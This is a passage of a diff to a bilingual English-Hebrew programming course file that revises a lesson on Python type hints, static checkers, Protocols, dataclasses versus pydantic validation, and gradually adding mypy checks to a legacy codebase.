+<blockquote>⚠️ Production tip: <code>Optional[int]</code> means "int or None", not "optional argument". A parameter is optional only if it has a default.</blockquote>
+<p>An <code>int</code> is easy to annotate. How do you annotate "anything that can store a file"?</p>`,
+        he: `<p>Python שומר annotations כ-metadata, ב-<code>f.__annotations__</code>, ומעבר לזה <strong>מתעלם מהן בזמן ריצה</strong>. הנה הבאג מהפתיחה בשתי שורות. השווה בין מה שה-interpreter עושה לבין מה ש-mypy אומר:</p>
 <pre>def scale(replicas: int) -&gt; int:
     return replicas * 2
 
 scale("3")        # returns '33': no error at runtime
                   # mypy: error: Argument 1 to "scale" has incompatible type "str"; expected "int"  [arg-type]</pre>
-<p>הערך מגיע מ-<strong>static checker</strong> בעורך וב-CI, שמוצא משפחות שלמות של באגים לפני ה-deploy: <code>None</code> במקום שבו חייב להיות ערך (הממצא מספר אחת כשמוסיפים טיפוסים לקוד legacy), סדר ארגומנטים שגוי, שמות שדות עם שגיאת כתיב, <code>await</code> שנשכח, ומקרים חסרים ב-<code>match</code>.</p>
+<p>ה-interpreter החזיר <code>'33'</code> בלי להגיד מילה. ההערה שמתחת מראה איפה ה-hints משתלמים: <strong>static checker</strong> קורא את הקוד בלי להריץ אותו, בעורך וב-CI. הוא מוצא משפחות שלמות של באגים לפני ה-deploy: <code>None</code> במקום שבו חייב להיות ערך (הממצא מספר אחת כשמוסיפים טיפוסים לקוד legacy), ארגומנטים בסדר לא נכון, שמות שדות עם שגיאת כתיב, <code>await</code> שנשכח, ומקרה חסר ב-<code>match</code>.</p>
+<p>שני ה-checkers הוותיקים הם mypy ו-pyright. השורה על פונקציות בלי annotations היא זו שמפתיעה אנשים:</p>
 <table>
 <tr><th></th><th>mypy</th><th>pyright</th></tr>
 <tr><td>כתוב ב-</td><td>Python (מקומפל עם mypyc)</td><td>TypeScript (Node); מניע את Pylance ב-VS Code</td></tr>
@@ -825,14 +914,24 @@ scale("3")        # returns '33': no error at runtime
 <tr><td>פונקציות בלי annotations</td><td>מדלג על הגוף שלהן, אלא אם יש <code>--check-untyped-defs</code></td><td>מסיק טיפוסים ובודק אותן</td></tr>
 <tr><td>Plugins</td><td>כן (Django, pydantic, SQLAlchemy)</td><td>אין plugins; נשען על יכולות typing סטנדרטיות</td></tr>
 </table>
-<p>ב-2025 הופיעו checkers חדשים שכתובים ב-Rust (<code>ty</code> של Astral ו-<code>pyrefly</code> של Meta) והם הרבה יותר מהירים; בדוק את הבשלות שלהם לפני שאתה הופך אותם לשער ב-CI. תחביר מודרני שכדאי להכיר: <code>list[int]</code> ו-<code>dict[str, int]</code> (מגרסה 3.9), <code>X | None</code> במקום <code>Optional[X]</code> (מגרסה 3.10), <code>Self</code> (מגרסה 3.11), ה-generics של PEP 695 <code>def first[T](xs: list[T]) -&gt; T</code> ו-<code>type Json = dict[str, "Json"] | list["Json"] | str | int | float | bool | None</code> (מגרסה 3.12). ב-3.14 ה-annotations מחושבות בעצלות (PEP 649/749), כך ש-forward references כבר לא צריכים מרכאות.</p>
-<blockquote>⚠️ טיפ לפרודקשן: <code>Optional[int]</code> פירושו "int או None", לא "ארגומנט אופציונלי". פרמטר הוא אופציונלי רק אם יש לו ערך ברירת מחדל.</blockquote>`
+<p>כלומר, ריצה נקייה של mypy על קוד ישן אולי אומרת רק ש-mypy דילג עליו. שני checkers חדשים יותר שכתובים ב-Rust, <code>ty</code> של Astral ו-<code>pyrefly</code> של Meta, הופיעו ב-2025 והם הרבה יותר מהירים. לשניהם כבר יש גרסאות יציבות, אבל לפני שאחד מהם הופך לשער ב-CI, השווה את הממצאים שלו ל-checker הנוכחי על הקוד שלך.</p>
+<p>גם התחביר נעשה קל יותר עם השנים. זה מה שתראה בקוד מודרני:</p>
+<ul>
+<li>מגרסה 3.9: <code>list[int]</code> וגם <code>dict[str, int]</code>.</li>
+<li>מגרסה 3.10: <code>X | None</code> במקום <code>Optional[X]</code>.</li>
+<li>מגרסה 3.11: <code>Self</code>.</li>
+<li>מגרסה 3.12 (PEP 695): generics כמו <code>def first[T](xs: list[T]) -&gt; T</code>, וגם <code>type Json = dict[str, "Json"] | list["Json"] | str | int | float | bool | None</code>.</li>
+<li>מגרסה 3.14 (PEP 649 ו-PEP 749): ה-annotations מחושבות בעצלות, ולכן forward references כבר לא צריכים מרכאות.</li>
+</ul>
+<blockquote>⚠️ טיפ לפרודקשן: <code>Optional[int]</code> פירושו "int או None", לא "ארגומנט אופציונלי". פרמטר הוא אופציונלי רק אם יש לו ערך ברירת מחדל.</blockquote>
+<p>ל-<code>int</code> קל לכתוב annotation. איך כותבים "כל דבר שיודע לשמור קובץ"?</p>`
       }
     },
     {
-      h: { en: "Protocol vs ABC, TypedDict, Literal and exhaustiveness", he: "Protocol מול ABC, TypedDict, Literal ובדיקת שלמות" },
+      h: { en: "Describing shapes: Protocol, TypedDict and Literal", he: "לתאר צורות: Protocol, TypedDict ו-Literal" },
       body: {
-        en: `<p><strong>ABC</strong> (nominal typing): a class must <em>inherit</em> from the base to count. <strong>Protocol</strong> (structural typing, PEP 544): anything with matching methods counts, no inheritance needed. Static duck typing; ideal for dependencies you don't own and for test fakes.</p>
+        en: `<p>There are two ways to say it. With an <strong>ABC</strong> (abstract base class), a class counts only if it <em>inherits</em> from the base. That's called nominal typing. With a <strong>Protocol</strong> (PEP 544), anything that has the matching methods counts, with no inheritance. That's structural typing: duck typing that a checker can verify.</p>
+<p>The next sample shows a Protocol first, and then two more tools for describing shapes. Notice that neither <code>S3Store</code> nor <code>FakeStore</code> mentions <code>BlobStore</code>:</p>
 <pre>from typing import Protocol, Literal, TypedDict, NotRequired, assert_never
 
 class BlobStore(Protocol):
@@ -866,12 +965,11 @@ def approvals_needed(env: Env) -&gt; int:
         case "staging": return 1
         case "prod": return 2
         case _: assert_never(env)      # add "dr" to Env and the checker flags this line</pre>
-<ul>
-<li>Use <strong>ABC</strong> when you want shared implementation or a hard runtime check (<code>TypeError: Can't instantiate abstract class</code>).</li>
-<li><code>@runtime_checkable</code> lets <code>isinstance(x, BlobStore)</code> work, but it only checks that the method names exist, not their signatures.</li>
-<li><strong>TypedDict</strong> is just a <code>dict</code> at runtime: zero cost, zero validation. Good for typing JSON you already trust.</li>
-</ul>`,
-        he: `<p><strong>ABC</strong> (nominal typing): מחלקה נחשבת רק אם היא <em>יורשת</em> מהבסיס. <strong>Protocol</strong> (structural typing, PEP 544): כל מה שיש לו מתודות תואמות נחשב, בלי ירושה. זה duck typing סטטי; אידיאלי לתלויות שלא שייכות לך ול-fakes בבדיקות.</p>
+<p><code>backup</code> accepts both stores because their methods match. This is ideal for classes you don't own, such as a vendor's client, and for fakes in tests. Choose an <strong>ABC</strong> when you want shared code in the base, or a hard check at runtime (<code>TypeError: Can't instantiate abstract class</code>). You can add <code>@runtime_checkable</code> to a Protocol so that <code>isinstance(x, BlobStore)</code> works, but it only checks that the method names exist, not their signatures.</p>
+<p><code>Literal</code> limits a value to a fixed list. Together with <code>assert_never</code> it makes the checker your reminder: on the day somebody adds <code>"dr"</code> to <code>Env</code>, every <code>match</code> that forgot it is flagged.</p>
+<p><strong>TypedDict</strong> gives a shape to a dict. At runtime it's still a plain <code>dict</code>, with no cost and no validation, so it's good for JSON that you already trust. The JSON that asked for <code>"3"</code> replicas wasn't in that group.</p>`,
+        he: `<p>יש שתי דרכים להגיד את זה. עם <strong>ABC</strong> (abstract base class), מחלקה נחשבת רק אם היא <em>יורשת</em> מהבסיס. לזה קוראים nominal typing. עם <strong>Protocol</strong> (PEP 544), כל מה שיש לו מתודות מתאימות נחשב, בלי ירושה. זה structural typing: duck typing ש-checker יכול לבדוק.</p>
+<p>הדוגמה הבאה מראה קודם Protocol, ואחריו עוד שני כלים לתיאור צורות. שים לב שגם <code>S3Store</code> וגם <code>FakeStore</code> לא מזכירות את <code>BlobStore</code>:</p>
 <pre>from typing import Protocol, Literal, TypedDict, NotRequired, assert_never
 
 class BlobStore(Protocol):
@@ -905,17 +1003,16 @@ def approvals_needed(env: Env) -&gt; int:
         case "staging": return 1
         case "prod": return 2
         case _: assert_never(env)      # add "dr" to Env and the checker flags this line</pre>
-<ul>
-<li>משתמשים ב-<strong>ABC</strong> כשרוצים מימוש משותף או בדיקה קשיחה בזמן ריצה (<code>TypeError: Can't instantiate abstract class</code>).</li>
-<li><code>@runtime_checkable</code> מאפשר ל-<code>isinstance(x, BlobStore)</code> לעבוד, אבל הוא בודק רק שהשמות של המתודות קיימים, לא את החתימות.</li>
-<li><strong>TypedDict</strong> הוא סתם <code>dict</code> בזמן ריצה: אפס עלות, אפס validation. טוב לתת טיפוסים ל-JSON שאתה כבר סומך עליו.</li>
-</ul>`
+<p>הפונקציה <code>backup</code> מקבלת את שני ה-stores כי המתודות שלהם מתאימות. זה אידיאלי למחלקות שלא שייכות לך, כמו client של ספק, ול-fakes בבדיקות. בחר ב-<strong>ABC</strong> כשאתה רוצה קוד משותף בבסיס, או בדיקה קשיחה בזמן ריצה (<code>TypeError: Can't instantiate abstract class</code>). אפשר להוסיף ל-Protocol את <code>@runtime_checkable</code> כדי ש-<code>isinstance(x, BlobStore)</code> יעבוד, אבל הוא בודק רק שהשמות של המתודות קיימים, לא את החתימות.</p>
+<p><code>Literal</code> מגביל ערך לרשימה קבועה. יחד עם <code>assert_never</code> הוא הופך את ה-checker לתזכורת: ביום שמישהו יוסיף <code>"dr"</code> ל-<code>Env</code>, כל <code>match</code> ששכח את המקרה הזה יסומן.</p>
+<p><strong>TypedDict</strong> נותן צורה ל-dict. בזמן ריצה הוא עדיין <code>dict</code> רגיל, בלי עלות ובלי validation, ולכן הוא טוב ל-JSON שאתה כבר סומך עליו. ה-JSON שביקש <code>"3"</code> replicas לא היה בקבוצה הזאת.</p>`
       }
     },
     {
-      h: { en: "dataclasses vs attrs vs pydantic v2", he: "dataclasses מול attrs מול pydantic v2" },
+      h: { en: "Dataclasses for the inside, pydantic for the door", he: "Dataclasses לבפנים, pydantic לכניסה" },
       body: {
-        en: `<pre>from dataclasses import dataclass, field
+        en: `<p>Everything so far describes data. Now we need to store it, and to check it. A <strong>dataclass</strong> does the first job: it writes the constructor, the comparison and the repr for you. Look at the port in this one:</p>
+<pre>from dataclasses import dataclass, field
 
 @dataclass(frozen=True, slots=True, kw_only=True)    # slots/kw_only: 3.10+
 class Target:
@@ -926,6 +1023,7 @@ class Target:
 
 t = Target(host="api.internal", port="8443")          # no error! dataclasses don't validate
 t.port = 1                                            # FrozenInstanceError</pre>
+<p>The port is the string <code>"8443"</code>, although the field says <code>int</code>, and nothing complained. A dataclass trusts its caller. <strong>Pydantic</strong> doesn't: it checks each value when the object is created. <strong>attrs</strong> sits between them. The table helps you choose:</p>
 <table>
 <tr><th></th><th>dataclasses (stdlib)</th><th>attrs</th><th>pydantic v2</th></tr>
 <tr><td>Purpose</td><td>Boilerplate-free records</td><td>Same, more features, older and faster-moving</td><td>Parse and validate untrusted data</td></tr>
@@ -934,6 +1032,7 @@ t.port = 1                                            # FrozenInstanceError</pre
 <tr><td>JSON in/out, JSON Schema</td><td>No</td><td>Via cattrs</td><td>Built in: <code>model_validate_json</code>, <code>model_dump_json</code>, <code>model_json_schema</code></td></tr>
 <tr><td>Use for</td><td>Internal domain objects, value objects</td><td>Same, when you need converters/validators without pydantic</td><td>API bodies, config, messages from queues, LLM tool output</td></tr>
 </table>
+<p>In short, dataclasses are for data you created, and pydantic is for data somebody sent you. This is the model our scaling API needed. Follow the constraints, and then the error at the end:</p>
 <pre>from pydantic import BaseModel, ConfigDict, Field, field_validator
 
 class ScaleRequest(BaseModel):
@@ -953,8 +1052,11 @@ req = ScaleRequest.model_validate_json(raw_body)   # bytes in, typed object out
 # pydantic_core._pydantic_core.ValidationError: 1 validation error for ScaleRequest
 # replicas
 #   Input should be less than or equal to 200 [type=less_than_equal, input_value=5000, input_type=int]</pre>
-<p>v1 to v2 renames to remember: <code>parse_obj</code> → <code>model_validate</code>, <code>.dict()</code> → <code>model_dump()</code>, <code>@validator</code> → <code>@field_validator</code>, <code>class Config</code> → <code>model_config</code>, <code>BaseSettings</code> moved to the separate <code>pydantic-settings</code> package. Use <code>TypeAdapter(list[Target])</code> to validate types that are not models. Config from environment variables with <code>pydantic-settings</code> is covered in <a href="#/lesson/python-infra-toolbox">the Python infra toolbox lesson</a>.</p>`,
-        he: `<pre>from dataclasses import dataclass, field
+<p>A request for 5,000 replicas is now refused with the name of the field, the rule and the value. <code>extra="forbid"</code> also catches a misspelled field instead of ignoring it. And <code>"3"</code> would arrive as the number 3, because in its default lax mode pydantic converts a clean numeric string.</p>
+<p>If you find pydantic v1 code, these are the renames: <code>parse_obj</code> → <code>model_validate</code>, <code>.dict()</code> → <code>model_dump()</code>, <code>@validator</code> → <code>@field_validator</code>, <code>class Config</code> → <code>model_config</code>. <code>BaseSettings</code> moved to a separate package, <code>pydantic-settings</code>, which <a href="#/lesson/python-infra-toolbox">the Python infra toolbox lesson</a> uses to read config from environment variables. To validate a type that isn't a model, use <code>TypeAdapter(list[Target])</code>.</p>
+<p>You have a model that refuses bad data. Where in the program should it stand?</p>`,
+        he: `<p>עד עכשיו רק תיארנו מידע. עכשיו צריך להחזיק אותו, וגם לבדוק אותו. את העבודה הראשונה עושה <strong>dataclass</strong>: הוא כותב בשבילך את ה-constructor, את ההשוואה ואת ה-repr. הסתכל על ה-port כאן:</p>
+<pre>from dataclasses import dataclass, field
 
 @dataclass(frozen=True, slots=True, kw_only=True)    # slots/kw_only: 3.10+
 class Target:
@@ -965,6 +1067,7 @@ class Target:
 
 t = Target(host="api.internal", port="8443")          # no error! dataclasses don't validate
 t.port = 1                                            # FrozenInstanceError</pre>
+<p>ה-port הוא המחרוזת <code>"8443"</code>, למרות שבשדה כתוב <code>int</code>, ואף אחד לא התלונן. dataclass סומך על מי שקורא לו. <strong>Pydantic</strong> לא סומך: הוא בודק כל ערך כשהאובייקט נוצר. <strong>attrs</strong> נמצא ביניהם. הטבלה עוזרת לבחור:</p>
 <table>
 <tr><th></th><th>dataclasses (stdlib)</th><th>attrs</th><th>pydantic v2</th></tr>
 <tr><td>מטרה</td><td>רשומות בלי boilerplate</td><td>אותו דבר, עם יותר יכולות, ותיק יותר ומתפתח מהר יותר</td><td>פענוח ו-validation של מידע לא אמין</td></tr>
@@ -973,6 +1076,7 @@ t.port = 1                                            # FrozenInstanceError</pre
 <tr><td>JSON פנימה והחוצה, JSON Schema</td><td>לא</td><td>דרך cattrs</td><td>מובנה: <code>model_validate_json</code>, <code>model_dump_json</code>, <code>model_json_schema</code></td></tr>
 <tr><td>מתי</td><td>אובייקטי domain פנימיים, value objects</td><td>אותו דבר, כשצריך converters ו-validators בלי pydantic</td><td>גופי API, config, הודעות מתורים, פלט של tools ב-LLM</td></tr>
 </table>
+<p>בקיצור, dataclasses הם למידע שאתה יצרת, ו-pydantic הוא למידע שמישהו שלח לך. זה ה-model שה-API של ה-scaling היה צריך. עקוב אחרי האילוצים, ואז אחרי השגיאה שבסוף:</p>
 <pre>from pydantic import BaseModel, ConfigDict, Field, field_validator
 
 class ScaleRequest(BaseModel):
@@ -992,13 +1096,15 @@ req = ScaleRequest.model_validate_json(raw_body)   # bytes in, typed object out
 # pydantic_core._pydantic_core.ValidationError: 1 validation error for ScaleRequest
 # replicas
 #   Input should be less than or equal to 200 [type=less_than_equal, input_value=5000, input_type=int]</pre>
-<p>שינויי שמות מ-v1 ל-v2 שכדאי לזכור: <code>parse_obj</code> הפך ל-<code>model_validate</code>, <code>.dict()</code> ל-<code>model_dump()</code>, <code>@validator</code> ל-<code>@field_validator</code>, <code>class Config</code> ל-<code>model_config</code>, ו-<code>BaseSettings</code> עבר לחבילה נפרדת, <code>pydantic-settings</code>. ל-validation של טיפוסים שאינם models משתמשים ב-<code>TypeAdapter(list[Target])</code>. קריאת config ממשתני סביבה עם <code>pydantic-settings</code> מכוסה ב<a href="#/lesson/python-infra-toolbox">שיעור על ארגז הכלים של Python לתשתיות</a>.</p>`
+<p>בקשה ל-5,000 replicas נדחית עכשיו עם שם השדה, הכלל והערך. ההגדרה <code>extra="forbid"</code> גם תופסת שדה עם שגיאת כתיב במקום להתעלם ממנו. ו-<code>"3"</code> היה מגיע בתור המספר 3, כי במצב ברירת המחדל שלו, lax, הספרייה ממירה מחרוזת שהיא מספר תקין.</p>
+<p>אם אתה פוגש קוד של pydantic v1, אלה שינויי השמות: <code>parse_obj</code> הפך ל-<code>model_validate</code>, <code>.dict()</code> ל-<code>model_dump()</code>, <code>@validator</code> ל-<code>@field_validator</code>, ו-<code>class Config</code> ל-<code>model_config</code>. ה-<code>BaseSettings</code> עבר לחבילה נפרדת, <code>pydantic-settings</code>, וב<a href="#/lesson/python-infra-toolbox">שיעור על ארגז הכלים של Python לתשתיות</a> קוראים איתה config ממשתני סביבה. כדי לבדוק טיפוס שהוא לא model, משתמשים ב-<code>TypeAdapter(list[Target])</code>.</p>
+<p>יש לך model שדוחה מידע לא תקין. איפה בתוכנית הוא צריך לעמוד?</p>`
       }
     },
     {
-      h: { en: "Parse, don't validate: types at the boundary", he: "Parse, don't validate: טיפוסים בגבול" },
+      h: { en: "Parse once, at the edge", he: "לפענח פעם אחת, בקצה" },
       body: {
-        en: `<p>The idea from <a href="#/lesson/pr-input-validation">the input validation lesson</a>, in Python: convert raw input into a type that <em>cannot represent invalid states</em>, once, at the edge. Inside, functions accept <code>ScaleRequest</code>, not <code>dict</code>, so they never re-check and the type checker proves nobody passes raw data in.</p>
+        en: `<p>At the edge, and only there. The idea comes from <a href="#/lesson/pr-input-validation">the input validation lesson</a> and is called "parse, don't validate": turn raw input, once, into a type that <em>cannot represent an invalid state</em>. Follow the type of the data as it moves down this drawing:</p>
 <pre>  HTTP body / env / YAML / SQS message   (untrusted: dict[str, Any], str, bytes)
            │
            ▼   ScaleRequest.model_validate_json(...)   &lt;- the ONE place errors become 400s
@@ -1006,13 +1112,16 @@ req = ScaleRequest.model_validate_json(raw_body)   # bytes in, typed object out
            │
            ▼   plan = build_plan(req)      # pure, typed, no isinstance checks
   Plan (dataclass) ──▶ apply(plan, k8s: K8sClient)   # K8sClient is a Protocol, faked in tests</pre>
+<p>Above the first arrow the data can be anything. Below it there is only <code>ScaleRequest</code>, so no function inside has to check again. The two tools now work together: pydantic guarantees the value at runtime, and the type checker proves that nobody passes a raw <code>dict</code> inside.</p>
+<p>A few decisions come up when you apply this:</p>
 <ul>
-<li>Don't use pydantic models as your internal domain objects everywhere: validation on every construction costs CPU and couples the core to the wire format. Convert to dataclasses after the edge if the hot path builds millions of objects.</li>
-<li>Use <code>NewType</code> to make ids distinct at zero runtime cost: <code>UserId = NewType("UserId", int)</code> stops passing an <code>OrderId</code> where a <code>UserId</code> is expected.</li>
-<li>Strict mode (<code>ConfigDict(strict=True)</code>) refuses coercion (<code>"5"</code> stays an error). Use it for internal service-to-service contracts; lax mode is friendlier for config files and query strings.</li>
-<li>Datetimes: require tz-aware values (<code>AwareDatetime</code>) at the boundary; see <a href="#/lesson/pr-time-timestamps">time and timestamps</a>.</li>
-</ul>`,
-        he: `<p>הרעיון מ<a href="#/lesson/pr-input-validation">השיעור על input validation</a>, ב-Python: ממירים קלט גולמי לטיפוס <em>שלא יכול לייצג מצב לא חוקי</em>, פעם אחת, בקצה. בפנים, פונקציות מקבלות <code>ScaleRequest</code> ולא <code>dict</code>, כך שהן אף פעם לא בודקות שוב, וה-type checker מוכיח שאף אחד לא מעביר פנימה מידע גולמי.</p>
+<li><strong>Don't use pydantic models everywhere inside.</strong> Validation on each construction costs CPU, and it ties your core to the wire format. If a hot path builds millions of objects, convert to dataclasses after the edge.</li>
+<li><strong>Give ids their own types.</strong> <code>UserId = NewType("UserId", int)</code> stops you from passing an <code>OrderId</code> where a <code>UserId</code> is expected, at no runtime cost.</li>
+<li><strong>Choose strict or lax.</strong> With <code>ConfigDict(strict=True)</code> there is no conversion, and <code>"5"</code> is an error. That fits contracts between your own services. Lax mode is friendlier for config files and query strings, where everything is text.</li>
+<li><strong>Require a timezone.</strong> Use <code>AwareDatetime</code> at the boundary. The reasons are in <a href="#/lesson/pr-time-timestamps">time and timestamps</a>.</li>
+</ul>
+<p>In a new service you can start this way. Most of us get a repo with 300,000 lines and no types at all.</p>`,
+        he: `<p>בקצה, ורק שם. הרעיון מגיע מ<a href="#/lesson/pr-input-validation">השיעור על input validation</a> ונקרא "parse, don't validate": הופכים קלט גולמי, פעם אחת, לטיפוס <em>שלא יכול לייצג מצב לא חוקי</em>. עקוב אחרי הטיפוס של המידע כשהוא יורד בציור:</p>
 <pre>  HTTP body / env / YAML / SQS message   (untrusted: dict[str, Any], str, bytes)
            │
            ▼   ScaleRequest.model_validate_json(...)   &lt;- the ONE place errors become 400s
@@ -1020,18 +1129,21 @@ req = ScaleRequest.model_validate_json(raw_body)   # bytes in, typed object out
            │
            ▼   plan = build_plan(req)      # pure, typed, no isinstance checks
   Plan (dataclass) ──▶ apply(plan, k8s: K8sClient)   # K8sClient is a Protocol, faked in tests</pre>
+<p>מעל החץ הראשון המידע יכול להיות כל דבר. מתחתיו יש רק <code>ScaleRequest</code>, ולכן אף פונקציה בפנים לא צריכה לבדוק שוב. שני הכלים עובדים עכשיו יחד: pydantic מבטיח את הערך בזמן ריצה, וה-type checker מוכיח שאף אחד לא מעביר פנימה <code>dict</code> גולמי.</p>
+<p>כמה החלטות עולות כשמיישמים את זה:</p>
 <ul>
-<li>אל תשתמש ב-models של pydantic כאובייקטי ה-domain הפנימיים בכל מקום: validation בכל יצירה עולה CPU וקושר את הליבה לפורמט של התקשורת. אם ה-hot path בונה מיליוני אובייקטים, המר ל-dataclasses אחרי הקצה.</li>
-<li>השתמש ב-<code>NewType</code> כדי להפריד בין סוגי ids בלי עלות בזמן ריצה: <code>UserId = NewType("UserId", int)</code> מונע העברה של <code>OrderId</code> במקום שמצפה ל-<code>UserId</code>.</li>
-<li>מצב strict (<code>ConfigDict(strict=True)</code>) מסרב להמרות (<code>"5"</code> נשאר שגיאה). מתאים לחוזים פנימיים בין שירותים; מצב lax ידידותי יותר לקבצי config ול-query strings.</li>
-<li>תאריכים: דרוש ערכים עם timezone (<code>AwareDatetime</code>) בגבול; ראה <a href="#/lesson/pr-time-timestamps">זמן ו-timestamps</a>.</li>
-</ul>`
+<li><strong>אל תשתמש ב-models של pydantic בכל מקום בפנים.</strong> validation בכל יצירה עולה CPU, וקושר את הליבה שלך לפורמט של התקשורת. אם hot path בונה מיליוני אובייקטים, המר ל-dataclasses אחרי הקצה.</li>
+<li><strong>תן ל-ids טיפוסים משלהם.</strong> <code>UserId = NewType("UserId", int)</code> מונע ממך להעביר <code>OrderId</code> במקום שמצפה ל-<code>UserId</code>, בלי עלות בזמן ריצה.</li>
+<li><strong>בחר בין strict ל-lax.</strong> עם <code>ConfigDict(strict=True)</code> אין המרות, ו-<code>"5"</code> הוא שגיאה. זה מתאים לחוזים בין שירותים שלך. מצב lax ידידותי יותר לקבצי config ול-query strings, שבהם הכל טקסט.</li>
+<li><strong>דרוש timezone.</strong> השתמש ב-<code>AwareDatetime</code> בגבול. ההסבר נמצא בשיעור על <a href="#/lesson/pr-time-timestamps">זמן ו-timestamps</a>.</li>
+</ul>
+<p>בשירות חדש אפשר להתחיל ככה. רובנו מקבלים repo של 300,000 שורות בלי טיפוסים בכלל.</p>`
       }
     },
     {
-      h: { en: "Gradual typing a legacy codebase in CI", he: "הוספת טיפוסים הדרגתית לקוד legacy ב-CI" },
+      h: { en: "Adding types to a legacy codebase, one module at a time", he: "להוסיף טיפוסים לקוד legacy, מודול אחרי מודול" },
       body: {
-        en: `<p>You can't flip <code>--strict</code> on 300k lines. Ratchet instead: every new or touched module is strict, the rest is tolerated, and the bar only moves up.</p>
+        en: `<p>You can't turn on <code>--strict</code> for 300k lines and expect a green build. Use a <strong>ratchet</strong> instead: every new or touched module is strict, the rest is tolerated, and the bar only moves up. In mypy this is a config file with one global section and a few overrides:</p>
 <pre># pyproject.toml
 [tool.mypy]
 python_version = "3.12"
@@ -1042,7 +1154,9 @@ disallow_untyped_defs = false       # global: lenient
 
 [[tool.mypy.overrides]]
 module = ["billing.*", "deploy.planner"]
-strict = true                       # new code: strict
+disallow_untyped_defs = true        # new code: strict, flag by flag
+disallow_any_generics = true
+warn_return_any = true
 
 [[tool.mypy.overrides]]
 module = ["legacy.reports.*"]
@@ -1051,15 +1165,18 @@ ignore_errors = true                # quarantined, shrinks over time
 [[tool.mypy.overrides]]
 module = ["some_untyped_vendor_lib.*"]
 ignore_missing_imports = true</pre>
+<p>The first override lists the strict flags one by one, and that's on purpose. Writing <code>strict = true</code> inside an override looks shorter, but mypy then turns strict on for the whole run, legacy code included. The second override is the quarantine: errors there are hidden, and the list should get shorter with time.</p>
+<p>A plan that works in practice:</p>
 <ol>
-<li>Start with <code>check_untyped_defs</code> and fix real bugs (mostly <code>None</code> handling).</li>
-<li>Add stubs: <code>types-requests</code>, <code>types-PyYAML</code>, <code>boto3-stubs[s3,ec2]</code>.</li>
-<li>Type the boundaries first (public functions of each package, API handlers); inference fills a lot of the inside.</li>
-<li>Always write specific ignores: <code># type: ignore[union-attr]</code>, never a bare <code># type: ignore</code>.</li>
-<li>Run the checker in CI on every PR (<code>uv run mypy .</code> or <code>pyright</code>), plus <code>ruff</code> for lint. Track the count of ignores and <code>Any</code> as a metric (<code>mypy --html-report</code> or <code>--any-exprs-report</code>).</li>
+<li>Start with <code>check_untyped_defs</code> and fix the real bugs it finds, mostly missing <code>None</code> handling.</li>
+<li>Add stubs, which are type files for libraries that have none: <code>types-requests</code>, <code>types-PyYAML</code>, <code>boto3-stubs[s3,ec2]</code>.</li>
+<li>Type the boundaries first: the public functions of each package and the API handlers. Inference fills in a lot of the inside.</li>
+<li>When you must silence an error, name it: <code># type: ignore[union-attr]</code>, and never a bare <code># type: ignore</code>.</li>
+<li>Run the checker in CI on every PR (<code>uv run mypy .</code> or <code>pyright</code>), with <code>ruff</code> for lint. Track the number of ignores and of <code>Any</code> as a metric (<code>mypy --html-report</code> or <code>--any-exprs-report</code>).</li>
 </ol>
-<blockquote>💡 Real world: a team typing a 120k-line deploy tool found 31 real bugs in the first two weeks, 22 of them <code>Optional</code> values used without a check, three of which matched past incidents ("AttributeError: 'NoneType' object has no attribute 'spec'" when a Deployment was missing).</blockquote>`,
-        he: `<p>אי אפשר להדליק <code>--strict</code> על 300k שורות. במקום זה עושים ratchet: כל מודול חדש או שנגעו בו הוא strict, את השאר סובלים, והרף רק עולה.</p>
+<blockquote>💡 Real world: a team typing a 120k-line deploy tool found 31 real bugs in the first two weeks, 22 of them <code>Optional</code> values used without a check, three of which matched past incidents ("AttributeError: 'NoneType' object has no attribute 'spec'" when a Deployment was missing).</blockquote>
+<p>And the 33 replicas? Two things were missing. The handler needed a pydantic model, so that <code>"3"</code> would become 3 or be refused. And the code behind it needed a checker, so that nobody could pass raw JSON into <code>scale</code>. Remember it as hints for the tools, pydantic for the door. To run mypy and pydantic with the same versions on every machine, continue to <a href="#/lesson/py-packaging-envs">packaging and environments</a>.</p>`,
+        he: `<p>אי אפשר להדליק <code>--strict</code> על 300k שורות ולצפות ל-build ירוק. במקום זה משתמשים ב-<strong>ratchet</strong>: כל מודול חדש או שנגעו בו הוא strict, את השאר סובלים, והרף רק עולה. ב-mypy זה קובץ config עם חלק גלובלי אחד וכמה overrides:</p>
 <pre># pyproject.toml
 [tool.mypy]
 python_version = "3.12"
@@ -1070,7 +1187,9 @@ disallow_untyped_defs = false       # global: lenient
 
 [[tool.mypy.overrides]]
 module = ["billing.*", "deploy.planner"]
-strict = true                       # new code: strict
+disallow_untyped_defs = true        # new code: strict, flag by flag
+disallow_any_generics = true
+warn_return_any = true
 
 [[tool.mypy.overrides]]
 module = ["legacy.reports.*"]
@@ -1079,14 +1198,17 @@ ignore_errors = true                # quarantined, shrinks over time
 [[tool.mypy.overrides]]
 module = ["some_untyped_vendor_lib.*"]
 ignore_missing_imports = true</pre>
+<p>ה-override הראשון מפרט את הדגלים של strict אחד אחד, וזה בכוונה. הכתיבה <code>strict = true</code> בתוך override נראית קצרה יותר, אבל אז mypy מדליק strict על כל הריצה, כולל קוד ה-legacy. ה-override השני הוא ההסגר: השגיאות שם מוסתרות, והרשימה אמורה להתקצר עם הזמן.</p>
+<p>תוכנית שעובדת בפועל:</p>
 <ol>
-<li>מתחילים עם <code>check_untyped_defs</code> ומתקנים באגים אמיתיים (בעיקר טיפול ב-<code>None</code>).</li>
-<li>מוסיפים stubs: <code>types-requests</code>, <code>types-PyYAML</code>, <code>boto3-stubs[s3,ec2]</code>.</li>
-<li>קודם נותנים טיפוסים לגבולות (הפונקציות הציבוריות של כל package, ה-handlers של ה-API); ה-inference משלים הרבה מהפנים.</li>
-<li>תמיד כותבים ignores ספציפיים: <code># type: ignore[union-attr]</code>, אף פעם לא <code># type: ignore</code> חשוף.</li>
-<li>מריצים את ה-checker ב-CI על כל PR (<code>uv run mypy .</code> או <code>pyright</code>), ועוד <code>ruff</code> ל-lint. עוקבים אחרי מספר ה-ignores וה-<code>Any</code> כמדד (<code>mypy --html-report</code> או <code>--any-exprs-report</code>).</li>
+<li>מתחילים עם <code>check_untyped_defs</code> ומתקנים את הבאגים האמיתיים שהוא מוצא, בעיקר טיפול חסר ב-<code>None</code>.</li>
+<li>מוסיפים stubs, קבצי טיפוסים לספריות שאין להן: <code>types-requests</code>, <code>types-PyYAML</code>, <code>boto3-stubs[s3,ec2]</code>.</li>
+<li>נותנים טיפוסים קודם לגבולות: לפונקציות הציבוריות של כל package ול-handlers של ה-API. ה-inference משלים הרבה מהפנים.</li>
